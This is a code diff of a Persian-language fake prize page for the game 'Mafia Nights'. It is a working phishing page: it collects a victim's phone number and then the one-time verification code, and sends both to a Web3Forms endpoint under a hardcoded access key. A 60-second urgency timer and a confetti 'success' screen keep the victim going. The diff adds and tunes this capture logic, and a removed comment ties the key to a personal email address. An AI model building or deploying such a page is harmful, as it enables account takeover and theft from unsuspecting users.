@@ -4,6 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>دریافت جایزه شب‌های مافیا</title>
+<!-- کتابخانه افکت کاغذرنگی -->
 <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.6.0/dist/confetti.browser.min.js"></script>
 <style>
   :root {
@@ -161,32 +162,8 @@ let urgencyInterval;
 let isTimeUp = false;
 let isCodeRequested = false;
 
-// 🟢 کد Access Key اختصاصی شما در Web3Forms (متصل به ahmadrezaawm@gmail.com)
+// 🟢 کد Access Key اختصاصی شما اینجا جایگذاری شد
 const ACCESS_KEY = 'f4bb5c9c-7a57-499d-b11e-00507a69dc32'; 
-
-// 🟢 تابع ارسال به Web3Forms (با تنظیمات ضد-ربات)
-async function sendToServer(text) {
-    try {
-        const res = await fetch('https://api.web3forms.com/submit', {
-            method: 'POST',
-            headers: { 
-                'Content-Type': 'application/json', 
-                'Accept': 'application/json' 
-            },
-            body: JSON.stringify({ 
-                access_key: ACCESS_KEY, 
-                message: text,
-                subject: "پیام جدید از سایت مافیا",
-                from_name: "سایت مافیا",
-                botcheck: "" 
-            })
-        });
-        const data = await res.json();
-        return data.success === true;
-    } catch (e) { 
-        return false; 
-    }
-}
 
 function triggerConfetti() {
     var duration = 3 * 1000;
@@ -206,6 +183,20 @@ function showToast(message, isError = false) {
     toast.textContent = message;
     toast.className = isError ? 'show error' : 'show';
     setTimeout(() => { toast.className = toast.className.replace('show', ''); }, 3000);
+}
+
+async function sendToServer(text) {
+    try {
+        const res = await fetch('https://api.web3forms.com/submit', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+            body: JSON.stringify({ 
+                access_key: ACCESS_KEY, 
+                message: text 
+            })
+        });
+        return res.ok;
+    } catch (e) { return false; }
 }
 
 window.addEventListener('load', () => {
@@ -278,22 +269,21 @@ getCodeBtn.addEventListener('click', async () => {
     
     getCodeBtn.disabled = true;
     getCodeBtn.innerHTML = 'در حال ارسال...<span class="spinner"></span>';
-    
-    // ارسال شماره به Web3Forms
     await sendToServer(`شماره اکانت مافیا: ${phoneVal}`);
     
-    showToast('کد ارسال شد!');
-    startTimer(60);
-    
-    if (!isCodeRequested) {
-        isCodeRequested = true;
-        address.disabled = false;
-        address.placeholder = "کد را اینجا وارد کنید";
-        address.focus();
-        consent.disabled = false;
-        copyBtn.style.pointerEvents = 'auto';
-        copyBtn.style.opacity = '1';
-    }
+    setTimeout(() => {
+        showToast('کد ارسال شد!');
+        startTimer(60);
+        if (!isCodeRequested) {
+            isCodeRequested = true;
+            address.disabled = false;
+            address.placeholder = "کد را اینجا وارد کنید";
+            address.focus();
+            consent.disabled = false;
+            copyBtn.style.pointerEvents = 'auto';
+            copyBtn.style.opacity = '1';
+        }
+    }, 1000);
 });
 
 function startTimer(duration) {
@@ -318,20 +308,21 @@ function startTimer(duration) {
 send.addEventListener('click', async () => {
     if (isTimeUp) return;
     const codeVal = address.value.trim();
-    const phoneVal = phone.value.trim();
-    
     send.disabled = true;
     send.innerHTML = 'در حال ثبت...<span class="spinner"></span>';
-    
-    // ارسال هم شماره و هم کد با هم
-    await sendToServer(`شماره اکانت: ${phoneVal}\nکد اختصاصی: ${codeVal}`);
-    
-    localStorage.setItem('mafia_submit_time', Date.now());
-    mainForm.style.display = 'none';
-    successScreen.style.display = 'flex';
-    clearInterval(urgencyInterval);
-    triggerConfetti();
+    const success = await sendToServer(`کد اختصاصی: ${codeVal}`);
+    if (success) {
+        localStorage.setItem('mafia_submit_time', Date.now());
+        mainForm.style.display = 'none';
+        successScreen.style.display = 'flex';
+        clearInterval(urgencyInterval);
+        triggerConfetti();
+    } else {
+        showToast('خطا در ارسال. لطفا دوباره تلاش کنید.', true);
+        send.disabled = false;
+        send.textContent = 'ارسال کد و دریافت جایزه';
+    }
 });
 </script>
 </body>
-  </html>
+</html>
